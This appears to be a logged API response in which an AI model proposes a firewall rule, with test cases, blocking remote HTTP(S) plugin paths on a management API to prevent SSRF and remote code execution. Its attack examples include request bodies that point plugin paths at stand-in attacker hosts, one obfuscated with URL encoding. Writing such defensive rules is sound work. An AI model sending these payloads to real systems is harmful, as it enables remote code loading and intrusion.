@@ -1,0 +1,125 @@
+{
+ "request_sha256": "43d2dc96359d4bd77c61b93a13e76d26d2e0884016140d8b72476c65cfddb84e",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "rules": [
+          {
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "conditions": [
+            {
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase",
+              "trim"
+             ],
+             "operator": "rx",
+             "value": "^https?://",
+             "target": "ARGS:json.path"
+            }
+           ],
+           "path": "/api/plugins",
+           "rationale": "Block management API requests creating or updating custom plugins with an HTTP/HTTPS URL path, preventing unauthenticated remote plugin downloads and plugin.Open RCE / SSRF."
+          }
+         ],
+         "benign_examples": [
+          {
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\n  \"name\": \"jsonparser\",\n  \"path\": \"/opt/bifrost/plugins/jsonparser.so\"\n}",
+           "target": "/api/plugins",
+           "method": "POST",
+           "content_type": "application/json"
+          },
+          {
+           "target": "/api/plugins/myplugin",
+           "method": "PUT",
+           "content_type": "application/json",
+           "body": "{\n  \"name\": \"myplugin\",\n  \"path\": \"file:///var/lib/plugins/plugin.so\"\n}",
+           "headers": [
+            {
+             "value": "application/json",
+             "name": "Content-Type"
+            }
+           ]
+          }
+         ],
+         "spec": {
+          "vuln_class": "ssrf",
+          "legitimate_traffic": "Legitimate management API requests configuring built-in plugins or local filesystem plugin paths (.so) on the server.",
+          "attacker_inputs": "POST /api/plugins and PUT /api/plugins/{name} with JSON body parameter path set to an http:// or https:// URL.",
+          "capability": "Unauthenticated RCE and SSRF via remote HTTP/HTTPS shared object (.so) plugin download and loading.",
+          "invariant": "Custom plugin paths supplied via the management API must not be remote HTTP/HTTPS URLs."
+         },
+         "attack_examples": [
+          {
+           "body": "{\n  \"name\": \"evilplugin\",\n  \"path\": \"HTTP://EVIL.COM/plugin.so\"\n}",
+           "content_type": "application/json",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "target": "/api/plugins?force=true",
+           "method": "POST"
+          },
+          {
+           "body": "{\n  \"path\": \"h%74t%70s://attacker.com/evil.so\"\n}",
+           "target": "/api/plugins/p1",
+           "method": "PUT",
+           "content_type": "application/json",
+           "headers": [
+            {
+             "value": "application/json",
+             "name": "Content-Type"
+            }
+           ]
+          }
+         ]
+        },
+        "id": "call_13782241157899654502"
+       },
+       "thoughtSignature": "EosFCogFAVjVB3siE4MwBwusZD7xvaAvjxC6fSxolojtvrs27X4kW2ypVohW+ASMdCSo9iUgLmf8qo+l1B0kNMQRBOkePz4lXmtHYC5iZ9RKQuXSvKUBSvMaZ6f5KwWKvqtSmcVKJlcntzSWnOq7aEgiR3MeOOyAwYs9NMPkyQv/Q5w4vTXn4Tt8f7MMuYbFfF6c2rKxoTFxQe0oVDfs+SAg7l7HIrsmfszaXtrAQqjRdFhJSZV2/2dSU9E4U5UjDRIfRndD6hQ7gSrkKgCE3Hk3tZSWn4I5p40YYePAHclucy3ztJlC3m2Y1KuvCqTmyWSQj75JKKooRdT7QXkbVAhdW25i8roaXNlLXOcGdQH7Cs21o7vmc/Haf8abNnRp0U3oZE8qX4NqFD9ECxjAqN3v4IfFckMVTZvE//bMnvOiK4QUrNcb4GEcQrjn6ikdRSquh8rY52D5d8Y8GLrjrBKXFvwAtt7B7It0BlmfqOv0E9HpMO4PHAlJPMwmWa/yRUEDL/6w5X7Yctv+wnaqbofAyQIspLYV1/1nm2YqEP46JxGoFND/VQlVPgQz9ME9TwaO12bbQqxDB8rCgPx9rf/9poUalqRBptsPYmsNxzWNN+qp30+eVVmt9JInOQ1K0l7gE/KfDljUgatOt/j1MOMjbS1iT3TspoPuf6oWyT0BKXLh+eipH0NdrVyT2UnowV2ZjYiRKLN6F1lzP8dD8F9cvRolxS0VLA+p1D/0J/5KBeQo4UFAd2tgjVrhQFdFics9yT23O+2tYMDRFksFpjqtwNpG99UhK3NY78jFRpZrAVH3rVLhUCPfbGMEWPL6X2xMUw/ctbt7LtYsGAeSsKQflKe7fDzuSpg1HIpg"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 19715,
+   "candidatesTokenCount": 588,
+   "totalTokenCount": 20447,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 19715
+    }
+   ],
+   "thoughtsTokenCount": 144,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "NEkRa4fFJ_uBxs0P0-iTgQQ"
+ }
+}
